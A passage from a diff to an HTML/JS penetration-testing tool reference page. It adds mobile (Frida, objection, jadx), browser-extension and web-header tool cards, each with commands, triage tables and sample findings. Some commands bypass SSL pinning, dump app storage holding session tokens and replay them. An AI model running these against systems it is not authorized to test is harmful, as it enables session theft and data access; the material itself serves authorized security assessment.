@@ -48,6 +48,22 @@ header.top{position:sticky;top:0;z-index:20;background:linear-gradient(180deg,#1
 .chip[data-cat="recon"].on{background:#7f77dd;color:#26215c;border-color:#7f77dd}
 .chip[data-cat="community"]{border-color:#5a2030;color:#ff9db0}
 .chip[data-cat="community"].on{background:#d4537e;color:#4b1528;border-color:#d4537e}
+.chip[data-cat="intel"]{border-color:#5f431c;color:#ffb37a}
+.chip[data-cat="intel"].on{background:#cf8a33;color:#2c1a04;border-color:#cf8a33}
+.chip[data-cat="fingerprint"]{border-color:#1c5059;color:#6ad6e0}
+.chip[data-cat="fingerprint"].on{background:#2f9aa8;color:#04282c;border-color:#2f9aa8}
+.chip[data-cat="mobile"]{border-color:#345a1c;color:#a8e06a}
+.chip[data-cat="mobile"].on{background:#6fa233;color:#16260a;border-color:#6fa233}
+.chip[data-cat="webapp"]{border-color:#5a2026;color:#ff8a90}
+.chip[data-cat="webapp"].on{background:#c6454e;color:#2a0709;border-color:#c6454e}
+.chip[data-cat="exploit"]{border-color:#5a3520;color:#ffa072}
+.chip[data-cat="exploit"].on{background:#c86a38;color:#2c1604;border-color:#c86a38}
+.chip[data-cat="creds"]{border-color:#4e1c48;color:#e59ad8}
+.chip[data-cat="creds"].on{background:#b84fa8;color:#2a0726;border-color:#b84fa8}
+.chip[data-cat="cloud"]{border-color:#1c3f5a;color:#8ac5ef}
+.chip[data-cat="cloud"].on{background:#4f9fd4;color:#06253c;border-color:#4f9fd4}
+.chip[data-cat="ext"]{border-color:#4e471c;color:#e0cf6a}
+.chip[data-cat="ext"].on{background:#b8a52a;color:#262204;border-color:#b8a52a}
 .count{color:var(--dim);font-size:12px;margin-left:auto}
 .addbtn{background:var(--accent);color:#2a0710;border:none;border-radius:8px;padding:8px 14px;font-size:13px;font-weight:700;cursor:pointer}
 .addbtn:hover{filter:brightness(1.08)}
@@ -87,18 +103,33 @@ body.oa .side,body.sc .side,body.ws .side{display:none}
 .side.collapsed .chips{display:none}
 .side .chip{width:100%;text-align:left;border-radius:10px;padding:10px 14px;font-size:13.5px}
 @media(max-width:860px){main{grid-template-columns:minmax(0,1fr)}.side{position:static}.side .chips{flex-direction:row;flex-wrap:wrap}.side .chip{width:auto}}
+/* fit narrow / minimized windows: wrap long content instead of clipping it */
+.sec p,.sec li,.ex{overflow-wrap:anywhere}
+.mono{overflow-wrap:anywhere}
+@media(max-width:620px){
+  main{padding:16px 13px 100px}
+  header.top{padding:12px 14px 10px}
+  .chead{padding:13px 14px;gap:8px}
+  .body{padding:2px 14px 16px}
+  table.f{font-size:12px}
+  table.f th,table.f td{padding:6px 7px}
+}
 .note{background:var(--panel2);border:1px solid var(--line);border-left:3px solid var(--nv);border-radius:9px;padding:12px 15px;color:var(--mut);font-size:13px;margin-bottom:18px}
 .note b{color:var(--tx)}
 .card{background:var(--panel);border:1px solid var(--line);border-radius:12px;margin-bottom:14px;overflow:hidden}
 .card.hide{display:none}
-.chead{display:flex;align-items:center;gap:12px;padding:15px 18px;cursor:pointer}
+.chead{display:flex;align-items:flex-start;gap:12px;padding:15px 18px;cursor:pointer}
+.chead-main{flex:1;min-width:0;display:flex;align-items:center;gap:10px;flex-wrap:wrap}
 .chead:hover{background:var(--panel2)}
-.chead .nm{font-size:16px;font-weight:650}
+.chead .nm{font-size:16px;font-weight:650;min-width:0;overflow-wrap:anywhere}
+.cact{display:flex;align-items:center;gap:6px;flex-shrink:0}
 .badge{font-size:10.5px;letter-spacing:.5px;text-transform:uppercase;padding:3px 8px;border-radius:5px;font-weight:700}
 .b-osint{background:#14322c;color:#5fe8c9}.b-easm{background:#16253f;color:#78b4ff}.b-recon{background:#2c2342;color:#c3a4ff}
+.b-intel{background:#3a2a16;color:#ffc896}.b-fingerprint{background:#16303a;color:#8fdce6}.b-mobile{background:#24321a;color:#bfe68f}
+.b-webapp{background:#3a1619;color:#ff9ba0}.b-exploit{background:#3a2516;color:#ffb48a}.b-creds{background:#331630;color:#e5a8dc}.b-cloud{background:#13293a;color:#8fc8ef}.b-ext{background:#33301a;color:#e0d27a}
 .b-arch{background:#3a241a;color:var(--arch)}
 .sub-t{color:var(--dim);font-size:12px}
-.chead .tag{color:var(--mut);font-size:13px;flex:1;min-width:0}
+.chead .tag{color:var(--mut);font-size:13px;min-width:0}
 .ar{color:var(--dim);transition:transform .15s;font-size:13px}
 .card.open .ar{transform:rotate(90deg)}
 .body{display:none;padding:2px 18px 18px;border-top:1px solid var(--line)}
@@ -115,7 +146,7 @@ pre{position:relative;background:var(--code);border:1px solid var(--line2);borde
 .copy:hover{color:var(--tx);border-color:var(--accent)}
 .copy.ok{color:var(--accent);border-color:var(--accent)}
 table.f{width:100%;border-collapse:collapse;font-size:12.6px;margin-top:4px}
-table.f th,table.f td{border:1px solid var(--line2);padding:7px 9px;text-align:left;vertical-align:top}
+table.f th,table.f td{border:1px solid var(--line2);padding:7px 9px;text-align:left;vertical-align:top;word-break:break-word}
 table.f th{background:var(--panel2);color:var(--mut);font-weight:600}
 .cls{font-weight:700;white-space:nowrap}
 .cls.TP{color:var(--tp)}.cls.FP{color:var(--fp)}.cls.NV{color:var(--nv)}.cls.INFO{color:var(--info)}
@@ -132,8 +163,8 @@ table.f th{background:var(--panel2);color:var(--mut);font-weight:600}
 .tag-doc{display:inline-block;font-size:11.5px;padding:3px 10px;border-radius:6px;text-decoration:none;background:#14302a;color:#7fe3c0;border:1px solid #1f4a3f;font-weight:600}
 .tag-cwe:hover,.tag-cve:hover,.tag-doc:hover{filter:brightness(1.15);text-decoration:none}
 /* ---- Output Analyzer ---- */
-.modeswitch{display:inline-flex;gap:4px;background:var(--panel2);border:1px solid var(--line);border-radius:9px;padding:3px;margin-top:11px}
-.modeswitch button{background:none;border:none;color:var(--mut);font:inherit;font-size:13px;padding:6px 15px;border-radius:7px;cursor:pointer;font-weight:600}
+.modeswitch{display:inline-flex;flex-wrap:wrap;gap:4px;background:var(--panel2);border:1px solid var(--line);border-radius:9px;padding:3px;margin-top:11px;max-width:100%}
+.modeswitch button{background:none;border:none;color:var(--mut);font:inherit;font-size:13px;padding:6px 15px;border-radius:7px;cursor:pointer;font-weight:600;white-space:nowrap;flex-shrink:0}
 .modeswitch button.on{background:var(--accent);color:#2a0710}
 .modeswitch button:hover:not(.on){color:var(--tx)}
 #analyzer{display:none}
@@ -317,8 +348,8 @@ footer{border-top:1px solid var(--line);padding:22px;color:var(--dim);font-size:
 .b-team{background:#3a1420;color:#ff9db0}
 .b-ai{background:#2a1c10;color:#e9c89a;border:1px solid #4a3414}
 nav.side a .st{color:var(--accent);font-weight:800}
-.del{background:#2a0a12;border:1px solid #5a2030;color:#ff8ba0;border-radius:6px;padding:3px 9px;font-size:11px;cursor:pointer;margin-left:6px}
-.edit{background:var(--panel2);border:1px solid var(--line2);color:var(--mut);border-radius:6px;padding:3px 9px;font-size:11px;cursor:pointer;margin-left:6px}
+.del{background:#2a0a12;border:1px solid #5a2030;color:#ff8ba0;border-radius:6px;padding:3px 9px;font-size:11px;cursor:pointer}
+.edit{background:var(--panel2);border:1px solid var(--line2);color:var(--mut);border-radius:6px;padding:3px 9px;font-size:11px;cursor:pointer}
 .edit:hover{color:var(--tx);border-color:var(--accent)}
 .b-edit{background:#14302a;color:#7fe3c0;border:1px solid #1f4a3f}
 .del:hover{border-color:var(--accent);color:#ffb3c0}
@@ -417,7 +448,7 @@ nav.side a .st{color:var(--accent);font-weight:800}
 
     <div id="qa_primary">
       <div class="fgrid">
-        <div class="frow"><label><b>*</b> Category</label><select id="f_cat"><option value="osint">OSINT &amp; Intel</option><option value="easm">Attack Surface</option><option value="recon">Recon &amp; Enum</option></select></div>
+        <div class="frow"><label><b>*</b> Category</label><select id="f_cat"><option value="osint">OSINT &amp; Intel</option><option value="intel">Internet Intel</option><option value="fingerprint">Tech Fingerprinting</option><option value="easm">Attack Surface</option><option value="recon">Recon &amp; Enum</option><option value="webapp">Web App</option><option value="mobile">Mobile Security</option><option value="exploit">Exploitation</option><option value="creds">Passwords &amp; Creds</option><option value="cloud">Cloud</option><option value="ext">Browser &amp; Ext</option></select></div>
         <div class="frow"><label>Repo / URL</label><input id="f_repo" type="text" placeholder="https://github.com/owner/repo"></div>
       </div>
       <div class="frow"><label>Upload repo ZIP</label>
@@ -472,7 +503,7 @@ nav.side a .st{color:var(--accent);font-weight:800}
 </footer>
 
 <script>
-const CATS={osint:["OSINT & Intel","b-osint"],easm:["Attack Surface","b-easm"],recon:["Recon & Enum","b-recon"]};
+const CATS={osint:["OSINT & Intel","b-osint"],intel:["Internet Intel","b-intel"],fingerprint:["Tech Fingerprinting","b-fingerprint"],easm:["Attack Surface","b-easm"],recon:["Recon & Enum","b-recon"],webapp:["Web App","b-webapp"],mobile:["Mobile Security","b-mobile"],exploit:["Exploitation","b-exploit"],creds:["Passwords & Creds","b-creds"],cloud:["Cloud","b-cloud"],ext:["Browser & Ext","b-ext"]};
 
 const TOOLS=[
 /* ============ SECTION A — OSINT ============ */
@@ -520,7 +551,7 @@ const TOOLS=[
  validate:`whois example.com | grep -iE 'registrant|email|org'\ndig +short MX example.com\ndig +short app.example.com && whois <ip> | grep -i netname`,
  ex:{t:"Executive Email Exposed Across Multiple Breaches",a:"ceo@example.com",e:"Maltego breach-transform cluster; corroborated via HIBP.",i:"High-value spear-phishing and credential-reuse target.",s:"M",r:"Credential reset, MFA, executive-protection monitoring."}},
 
-{id:"shodan",name:"Shodan (CLI)",cat:"osint",sub:"Internet intel",status:null,
+{id:"shodan",name:"Shodan (CLI)",cat:"intel",sub:"Internet intel",status:null,
  tag:"Search engine for internet-connected devices — query the target's exposure passively from the terminal.",
  what:"Query Shodan's internet-wide scan database for a target's IPs/domains to see open ports, banners, product/version strings, TLS details and matched CVEs — without sending packets to the target. Great for finding ICS, databases and dev panels the client doesn't know are exposed.",
  links:[["Lib/CLI","https://github.com/achillean/shodan-python"],["Docs","https://cli.shodan.io"]],
@@ -586,7 +617,7 @@ const TOOLS=[
  validate:`curl -s -o /dev/null -w "%{http_code}\\n" "https://drive.google.com/uc?id=<file_id>"\n# 200 unauthenticated => publicly accessible; open in an incognito browser to confirm`,
  ex:{t:"Sensitive Internal Document Publicly Shared via Google Drive",a:"jdoe@example.com → public Drive file",e:"GHunt surfaced the sharing; unauthenticated fetch returned HTTP 200 with internal content.",i:"Confidential data disclosure to anyone with the link.",s:"H",r:"Restrict sharing to named users; DLP for Drive; audit public links."}},
 
-{id:"censys",name:"Censys (CLI)",cat:"osint",sub:"Internet intel",status:null,
+{id:"censys",name:"Censys (CLI)",cat:"intel",sub:"Internet intel",status:null,
  tag:"Internet-wide host/cert database — strong for certificate-based asset discovery.",
  what:"Query Censys's internet scan data for hosts, services and TLS certs — passively. Especially strong for certificate asset discovery (every host presenting a cert for *.example.com) and precise field filtering. Note: legacy 'censys' CLI (Search v1/v2, deprecating) vs new 'cencli' (Platform API).",
  links:[["Legacy","https://github.com/censys/censys-python"],["New CLI","https://github.com/censys/cencli"],["Docs","https://docs.censys.com"]],
@@ -982,7 +1013,667 @@ const TOOLS=[
  check:["Parameterized endpoints → injection/IDOR/SSRF/redirect","API endpoints (/api, GraphQL, REST)","JS-referenced paths/secrets","Admin/debug/upload endpoints","Forms and fields (input surfaces)"],
  findings:[["Crawled endpoint proves injectable/unauth","TP","Real vuln","Reproduce the issue"],["Endpoint discovered (no weakness yet)","NV","Candidate","Manual/automated testing"],["Secret hardcoded in crawled JS","TP","Real exposure (after confirm)","Validate non-destructively"],["Normal public page","INFO","Expected","Document"]],
  validate:`curl -s -o /dev/null -w "%{http_code}\\n" "https://example.com/api/v2/orders?id=1"\ncat urls.txt | httpx -silent | nuclei -silent`,
- ex:{t:"IDOR in Order API Discovered via Crawled Endpoint",a:"https://example.com/api/v2/orders?id=<n>",e:"katana surfaced the endpoint; authorized testing shows changing id returns other users' orders without authorization checks.",i:"Unauthorized access to other users' data (broken object-level authorization).",s:"H",r:"Enforce per-object authorization server-side; unpredictable IDs; access-control tests."}}
+ ex:{t:"IDOR in Order API Discovered via Crawled Endpoint",a:"https://example.com/api/v2/orders?id=<n>",e:"katana surfaced the endpoint; authorized testing shows changing id returns other users' orders without authorization checks.",i:"Unauthorized access to other users' data (broken object-level authorization).",s:"H",r:"Enforce per-object authorization server-side; unpredictable IDs; access-control tests."}},
+
+/* ============ SECTION H — MOBILE ============ */
+{id:"mobsf",name:"MobSF",cat:"mobile",sub:"Mobile app scanner",status:null,
+ tag:"All-in-one static + dynamic analysis for Android (APK) and iOS (IPA) apps.",
+ what:"Mobile Security Framework automates static analysis of APK/IPA/source — permissions, hardcoded secrets, insecure storage, weak crypto, exported components — and provides a dynamic-analysis sandbox for runtime behaviour, API traffic and SSL-pinning checks. The first stop on any mobile engagement.",
+ links:[["GitHub","https://github.com/MobSF/Mobile-Security-Framework-MobSF"],["Docs","https://mobsf.github.io/docs"]],
+ install:`# Docker (recommended)\ndocker pull opensecurity/mobile-security-framework-mobsf:latest\ndocker run -it -p 8000:8000 opensecurity/mobile-security-framework-mobsf:latest\n# browse http://localhost:8000`,
+ usage:`# Upload the APK/IPA in the web UI, or via the REST API:\ncurl -F 'file=@app.apk' http://localhost:8000/api/v1/upload -H "Authorization:<APIKEY>"\n# then trigger scan + pull the JSON report`,
+ check:["Hardcoded API keys, secrets or tokens in the decompiled code/strings","Insecure data storage: cleartext in shared prefs, SQLite, external storage","Exported activities/services/receivers callable by other apps","Weak crypto, disabled SSL pinning, cleartext (HTTP) traffic","Over-broad permissions vs the app's stated function"],
+ findings:[["Hardcoded cloud key in decompiled code","TP","Confirmed secret exposure","Extract + verify the key is live"],["Exported activity with no permission guard","TP","Real attack surface","Invoke via adb/drozer to confirm"],["High-entropy string flagged as 'secret'","NV","May be an opaque ID, not a credential","Decode/test before reporting"],["Permission flagged but used legitimately","FP","Expected for the app's function","Document rationale"]],
+ validate:`# confirm an exported component is reachable\nadb shell am start -n com.target.app/.ExportedActivity\n# confirm cleartext storage\nadb shell run-as com.target.app cat /data/data/com.target.app/shared_prefs/*.xml`,
+ ex:{t:"Hardcoded Cloud Credentials in Android App",a:"com.target.app (classes.dex)",e:"MobSF static scan surfaced an AWS access key + secret in the decompiled code; the key authenticates against a live S3 bucket.",i:"Extracted keys allow direct access to backend cloud storage, bypassing the app entirely.",s:"H",r:"Remove secrets from the client; use short-lived tokens issued server-side; rotate the exposed key."}},
+
+{id:"frida",name:"Frida",cat:"mobile",sub:"Dynamic instrumentation",status:null,
+ tag:"Inject JavaScript into live apps to hook functions, bypass checks and inspect runtime behaviour.",
+ what:"A dynamic instrumentation toolkit that injects a JS engine into a running process (Android/iOS/desktop) so you can hook and rewrite functions at runtime — bypass root/jailbreak detection and SSL pinning, dump decrypted traffic, read in-memory secrets, and trace crypto calls. The backbone of mobile dynamic testing.",
+ links:[["Site","https://frida.re"],["GitHub","https://github.com/frida/frida"]],
+ install:`pip install frida-tools\n# push the matching frida-server to a rooted device/emulator\nadb push frida-server /data/local/tmp/ && adb shell "/data/local/tmp/frida-server &"`,
+ usage:`frida-ps -Uai                       # list installed apps\nfrida -U -f com.target.app -l hook.js --no-pause\n# common: SSL-pinning + root-detection bypass scripts from Frida CodeShare`,
+ check:["SSL pinning that blocks traffic interception (hookable)","Root/jailbreak or emulator detection gating functionality","Secrets, keys or tokens held in memory at runtime","Client-side auth/authorization checks that can be patched"],
+ findings:[["Cert pinning bypassed, cleartext API traffic captured","TP","Confirms interceptable sensitive traffic","Capture + review the proxied requests"],["Client-side auth check patched to unlock features","TP","Client trusts the device for authz","Confirm server does not re-check"],["Root detection bypassed (no further impact alone)","NV","Enables testing, not a finding itself","Pair with an actual weakness"],["Expected debug symbols present","INFO","Context only","Document"]],
+ validate:`# after bypassing pinning, proxy through Burp and confirm requests are visible\n# then confirm the server still enforces the check the client skipped`,
+ ex:{t:"Client-Side Authorization Bypass via Runtime Patching",a:"com.target.app \u2014 isPremiumUser()",e:"Frida hook forced isPremiumUser() to return true, unlocking paid features; the server never re-validated entitlement.",i:"Users can unlock paid/privileged functionality by tampering with the client.",s:"M",r:"Enforce all authorization server-side; never trust client-reported entitlement state."}},
+
+{id:"objection",name:"objection",cat:"mobile",sub:"Runtime mobile toolkit",status:null,
+ tag:"Frida-powered runtime exploration — pinning bypass, storage dumps and method hooks with no scripting.",
+ what:"A runtime mobile exploration toolkit built on Frida that wraps the common tasks in ready commands: disable SSL pinning and root detection, dump the keystore and local storage, list/hook class methods, and explore the filesystem — all without writing Frida scripts. Fastest way to get hands-on with a running app.",
+ links:[["GitHub","https://github.com/sensepost/objection"],["Wiki","https://github.com/sensepost/objection/wiki"]],
+ install:`pip install objection\n# needs frida-server running on the device (see Frida)`,
+ usage:`objection -g com.target.app explore\n# inside the REPL:\nandroid sslpinning disable\nandroid root disable\nandroid keystore list\nandroid hooking search classes auth`,
+ check:["SSL pinning / root detection easily disabled at runtime","Sensitive data in the keystore, shared prefs or SQLite","Local auth/biometric gates that can be bypassed","Class methods revealing business logic to hook"],
+ findings:[["Local storage dump reveals plaintext session token","TP","Sensitive data stored insecurely","Confirm token is valid + reusable"],["Biometric/local auth bypassed to reach app internals","TP","Local gate not backed server-side","Confirm sensitive action succeeds"],["Pinning disabled (no sensitive traffic found)","NV","Capability, not an impact","Review captured traffic"],["Expected app resources listed","INFO","Context","Document"]],
+ validate:`# confirm a dumped token works against the API\ncurl -H "Authorization: Bearer <token>" https://api.target.app/me`,
+ ex:{t:"Plaintext Session Token in Local Storage",a:"com.target.app \u2014 shared_prefs/session.xml",e:"objection dumped the app's shared prefs showing a long-lived bearer token in cleartext; the token authenticates to the production API.",i:"Any process or attacker with device access can steal and replay the session.",s:"H",r:"Store tokens in the Android Keystore/Keychain; use short-lived, revocable tokens."}},
+
+{id:"apktool",name:"apktool",cat:"mobile",sub:"APK reverse engineering",status:null,
+ tag:"Decode an APK's resources, manifest and smali, modify, and rebuild it.",
+ what:"Reverse-engineers Android APKs: decodes resources and the AndroidManifest to near-original form, disassembles the DEX to smali, and rebuilds/re-signs modified APKs. Used to read the manifest for exported components, inspect resources for secrets, and repackage apps for testing.",
+ links:[["Site","https://apktool.org"],["Kali","apktool"]],
+ install:`sudo apt install apktool\n# or grab the latest jar from https://apktool.org`,
+ usage:`apktool d app.apk -o app_src       # decode\n# inspect app_src/AndroidManifest.xml + res/ + smali/\napktool b app_src -o app_mod.apk    # rebuild after edits`,
+ check:["AndroidManifest: exported components, debuggable=true, backup allowed","Hardcoded secrets/URLs in res/values/strings.xml","Cleartext-traffic / network-security-config permissiveness","API endpoints and keys embedded in resources"],
+ findings:[["android:debuggable='true' in a release build","TP","Debuggable prod app","Confirm debugger attaches"],["API key in strings.xml confirmed live","TP","Secret exposure","Verify the key authenticates"],["Exported component without protection","NV","Attack surface candidate","Invoke to confirm impact"],["Standard resource strings","INFO","Expected","Document"]],
+ validate:`grep -riE 'debuggable|cleartextTraffic|allowBackup|exported' app_src/AndroidManifest.xml\ngrep -rniE "apikey|secret|https?://" app_src/res/values/strings.xml`,
+ ex:{t:"Release APK Shipped as Debuggable",a:"app.apk \u2014 AndroidManifest.xml",e:"apktool decode shows android:debuggable='true' in the production build; a debugger attaches to the running app.",i:"Attackers can attach a debugger to inspect memory, variables and runtime state on any device.",s:"M",r:"Set debuggable=false for release builds; enforce via CI build checks."}},
+
+{id:"jadx",name:"jadx",cat:"mobile",sub:"DEX to Java decompiler",status:null,
+ tag:"Decompile an APK's DEX back to readable Java for fast source review.",
+ what:"Decompiles Android DEX bytecode into readable Java source (CLI or the jadx-gui browser), making it far easier than smali to hunt for hardcoded secrets, endpoints, crypto usage and insecure logic. Pairs with apktool (resources/manifest) for a full static picture.",
+ links:[["GitHub","https://github.com/skylot/jadx"],["Kali","jadx"]],
+ install:`sudo apt install jadx\n# or download the release zip from GitHub (jadx-gui for the UI)`,
+ usage:`jadx -d out app.apk           # decompile to ./out\njadx-gui app.apk              # interactive browser with search\ngrep -rniE "https?://|apikey|secret|AES|password" out/`,
+ check:["Hardcoded secrets, keys, endpoints in decompiled source","Weak/hardcoded crypto keys and IVs, ECB mode","Insecure WebView settings (JS enabled, file access)","Business-logic auth checks done client-side"],
+ findings:[["Hardcoded AES key in source","TP","Static key defeats encryption","Confirm it decrypts stored/transmitted data"],["Backend URL + token in source","TP","Secret exposure","Verify the token is live"],["Obfuscated code, intent unclear","NV","Needs runtime confirmation","Pair with Frida/objection"],["Standard SDK code","INFO","Expected","Document"]],
+ validate:`# confirm a discovered key actually decrypts app data, or a URL/token is live\ncurl -s -o /dev/null -w "%{http_code}\\n" https://api.discovered.example/health`,
+ ex:{t:"Hardcoded Static AES Key Protecting Local Data",a:"com.target.app \u2014 CryptoUtil.java",e:"jadx decompilation shows a hardcoded AES key and fixed IV used to 'encrypt' locally stored data; anyone with the APK can derive the key and decrypt.",i:"Local encryption provides no protection — stored secrets are trivially recoverable.",s:"M",r:"Derive keys from the Keystore/user secret per device; never ship static keys; use random IVs."}},
+
+/* ============ SECTION I — BROWSER & EXTENSIONS ============ */
+{id:"wappalyzer",name:"Wappalyzer",cat:"ext",sub:"Tech fingerprinting",status:null,
+ tag:"Identify the frameworks, CMS, servers and libraries a site runs — browser extension or CLI.",
+ what:"Fingerprints a website's technology stack — CMS, frameworks, web server, JS libraries, analytics, WAF — from a browser extension or the command line. Fast way to map the stack so you can target version-specific CVEs and known weak components.",
+ links:[["Site","https://www.wappalyzer.com"],["GitHub","https://github.com/tunetheweb/wappalyzer"]],
+ install:`# Browser: install the Wappalyzer extension from the Chrome/Firefox store\n# CLI (community fork):\nnpm i -g wappalyzer`,
+ usage:`wappalyzer https://example.com\n# or browse the target with the extension and read the panel`,
+ check:["Outdated CMS/framework versions with known CVEs","End-of-life components (old jQuery, PHP, server)","Exposed admin frameworks / dev tooling","Third-party libraries to review for known vulns"],
+ findings:[["Outdated CMS version with a known RCE CVE","NV","Version intel, not yet confirmed","Confirm version + test the CVE safely"],["WAF/CDN fingerprinted","INFO","Defensive context","Document"],["Library flagged but version is patched","FP","Fingerprint matched name not version","Verify exact version"],["Framework reveals an admin path","NV","Lead for further testing","Probe the path"]],
+ validate:`curl -sI https://example.com | grep -i "server\\|x-powered-by"\nwhatweb https://example.com   # cross-check the fingerprint`,
+ ex:{t:"End-of-Life CMS Exposing Known Vulnerabilities",a:"https://example.com",e:"Wappalyzer fingerprinted an unsupported CMS version; the version is past end-of-life with multiple public CVEs, confirmed via the version string in the page source.",i:"Running EOL software means unpatched, publicly known vulnerabilities remain exploitable.",s:"M",r:"Upgrade to a supported release; subscribe to the vendor's security advisories."}},
+
+{id:"foxyproxy",name:"FoxyProxy",cat:"ext",sub:"Proxy switcher",status:null,
+ tag:"Browser extension to route traffic through Burp/ZAP with one click and per-URL rules.",
+ what:"A browser proxy manager that switches the browser's traffic through an intercepting proxy (Burp Suite, OWASP ZAP) on demand, with per-URL pattern rules so only in-scope hosts are proxied. Standard plumbing for web app testing.",
+ links:[["Site","https://getfoxyproxy.org"],["GitHub","https://github.com/foxyproxy"]],
+ install:`# install FoxyProxy from the Chrome/Firefox extension store`,
+ usage:`# add a proxy: 127.0.0.1:8080 (Burp)\n# add a URL pattern for in-scope hosts only, then toggle it on`,
+ check:["Scope discipline — only route in-scope hosts through the proxy","Burp/ZAP CA installed so HTTPS intercepts cleanly","Patterns don't leak out-of-scope traffic to the proxy"],
+ findings:[["N/A \u2014 FoxyProxy is testing plumbing, not a scanner","INFO","It enables interception; findings come from the proxy","Use Burp/ZAP to assess intercepted traffic"]],
+ validate:`# confirm traffic flows through Burp and only in-scope hosts are captured`,
+ ex:{t:"(Supporting tool \u2014 no standalone finding)",a:"browser \u2192 Burp",e:"FoxyProxy routes in-scope browser traffic to Burp for interception; findings are raised from what the proxy observes, not from FoxyProxy itself.",i:"Enables manual interception and tampering of in-scope web traffic.",s:"L",r:"Keep proxy rules scoped to authorized hosts only."}},
+
+{id:"cyberchef",name:"CyberChef",cat:"ext",sub:"Data transformation",status:null,
+ tag:"The 'cyber Swiss-army knife' \u2014 decode, decrypt, and transform data through chained operations.",
+ what:"A browser-based tool for encoding/decoding, encryption/decryption, compression and data analysis via drag-and-drop 'recipes' of chained operations (Base64, hex, URL, JWT decode, XOR, AES, magic auto-detect). Indispensable for making sense of tokens, blobs and captured data during an engagement. Runs fully client-side (host it locally for sensitive data).",
+ links:[["Live","https://gchq.github.io/CyberChef"],["GitHub","https://github.com/gchq/CyberChef"]],
+ install:`# use the hosted version, or self-host for sensitive data:\nwget https://github.com/gchq/CyberChef/releases/latest/download/CyberChef.zip\nunzip CyberChef.zip   # open the html locally`,
+ usage:`# paste data, build a recipe, e.g. "From Base64" \u2192 "From Hex" \u2192 "Magic"\n# JWT: use "JWT Decode" to read a token's header + claims`,
+ check:["Decode tokens/JWTs to inspect claims (alg=none, long expiry, sensitive data)","Reverse encoding on captured blobs to reveal structure","Detect weak/obfuscated encoding mistaken for encryption"],
+ findings:[["JWT decodes to show alg:none or weak secret","NV","Decoding reveals a lead","Confirm the server accepts a forged token"],["'Encrypted' value is actually Base64","TP","No real confidentiality","Show it decodes to plaintext"],["Expected encoded asset","INFO","Context","Document"]],
+ validate:`# for a JWT finding, confirm the server accepts a tampered/forged token`,
+ ex:{t:"Sensitive Data Exposed in Base64-'Encoded' Cookie",a:"Set-Cookie: profile=<base64>",e:"CyberChef 'From Base64' decoded a cookie to a JSON object containing the user's role and email in cleartext \u2014 no encryption or signing.",i:"Client-controlled, unsigned state can be tampered to escalate privileges (e.g. role=admin).",s:"M",r:"Sign/encrypt sensitive cookies server-side; never trust client-stored role data."}},
+
+{id:"hacktools",name:"HackTools",cat:"ext",sub:"Pentest cheat-sheet ext",status:null,
+ tag:"Browser extension with ready payloads \u2014 reverse shells, XSS, SQLi, LFI, encoders \u2014 at hand.",
+ what:"An all-in-one browser extension that keeps common offensive payloads and helpers one click away: reverse-shell generators, XSS/SQLi/LFI payload lists, encoders/decoders, hash tools and dork builders. A fast on-engagement reference, not a scanner.",
+ links:[["GitHub","https://github.com/LasCC/Hack-Tools"],["Store","Chrome/Firefox extension"]],
+ install:`# install HackTools from the Chrome/Firefox extension store (or load the repo unpacked)`,
+ usage:`# open the extension, pick a category (e.g. Reverse Shell), fill in IP/port, copy the payload`,
+ check:["Use generated payloads only against authorized, in-scope targets","Treat payloads as starting points \u2014 adapt to the target","Payloads are reference material, findings come from testing"],
+ findings:[["N/A \u2014 reference/helper, not a scanner","INFO","Findings come from the tests you run with it","Validate any payload's effect on the target"]],
+ validate:`# confirm any payload's behaviour against the authorized target before reporting`,
+ ex:{t:"(Reference tool \u2014 no standalone finding)",a:"engagement workflow",e:"HackTools supplies payload templates; the actual finding (e.g. an XSS) is proven by testing the target, not by the extension.",i:"Speeds up manual testing with ready payloads.",s:"L",r:"Only use against authorized scope."}},
+
+/* ============ SECTION J — WEB APP ============ */
+{id:"securityheaders",name:"Security Headers",cat:"webapp",sub:"HTTP header analysis",status:null,
+ tag:"Grade a site's HTTP security headers and spot missing protections in seconds.",
+ what:"Analyzes a site's HTTP response headers and grades the presence and configuration of security headers \u2014 HSTS, CSP, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy. Quick baseline check via the web service (securityheaders.com) or curl.",
+ links:[["Site","https://securityheaders.com"],["Docs","https://owasp.org/www-project-secure-headers/"]],
+ install:`# no install \u2014 use https://securityheaders.com, or curl:`,
+ usage:`curl -sI https://example.com\n# review for: Strict-Transport-Security, Content-Security-Policy,\n# X-Frame-Options, X-Content-Type-Options, Referrer-Policy`,
+ check:["Missing HSTS (allows protocol downgrade / SSL strip)","Missing or weak CSP (XSS mitigation absent)","Missing X-Frame-Options/frame-ancestors (clickjacking)","Missing X-Content-Type-Options (MIME sniffing)","Server/version banners leaking in headers"],
+ findings:[["No X-Frame-Options and no CSP frame-ancestors","TP","Page is framable \u2014 clickjacking","Build a PoC frame to confirm"],["Missing HSTS on an auth site","TP","Downgrade/strip risk","Confirm HTTP is reachable"],["CSP present but report-only","NV","Not enforced \u2014 context-dependent","Assess exploitability"],["Banner reveals server version","INFO","Info leak, low severity","Document"]],
+ validate:`curl -sI https://example.com | grep -iE "strict-transport|content-security|x-frame|x-content-type"\n# clickjacking: load the page in an <iframe> and confirm it renders`,
+ ex:{t:"Clickjacking via Missing Frame Protections",a:"https://example.com/account",e:"Response has no X-Frame-Options and no CSP frame-ancestors; a PoC page frames the account page and overlays decoy controls.",i:"An attacker can trick authenticated users into clicking hidden actions (UI redress).",s:"M",r:"Set X-Frame-Options: DENY (or SAMEORIGIN) and CSP frame-ancestors; add HSTS and CSP."}},
+
+{id:"observatory",name:"Mozilla Observatory",cat:"webapp",sub:"Web security scan",status:null,
+ tag:"Scores a site's headers, cookies, CSP and TLS config against modern best practice.",
+ what:"Mozilla's HTTP Observatory scans a site's security posture \u2014 headers, cookie flags, CSP strength, redirects, subresource integrity \u2014 and returns a letter grade with per-test pass/fail and remediation. A broader baseline than headers alone; pair with the TLS Observatory for crypto.",
+ links:[["Site","https://developer.mozilla.org/en-US/observatory"],["Docs","https://github.com/mdn/mdn-http-observatory"]],
+ install:`# use https://developer.mozilla.org/en-US/observatory, or the CLI:\npip install mdn-http-observatory`,
+ usage:`# web UI: enter the hostname and scan\n# CLI:\nmdn-http-observatory-scan example.com`,
+ check:["Cookies missing Secure / HttpOnly / SameSite","Weak or missing CSP","Missing SRI on third-party scripts","Redirect chain not enforcing HTTPS first"],
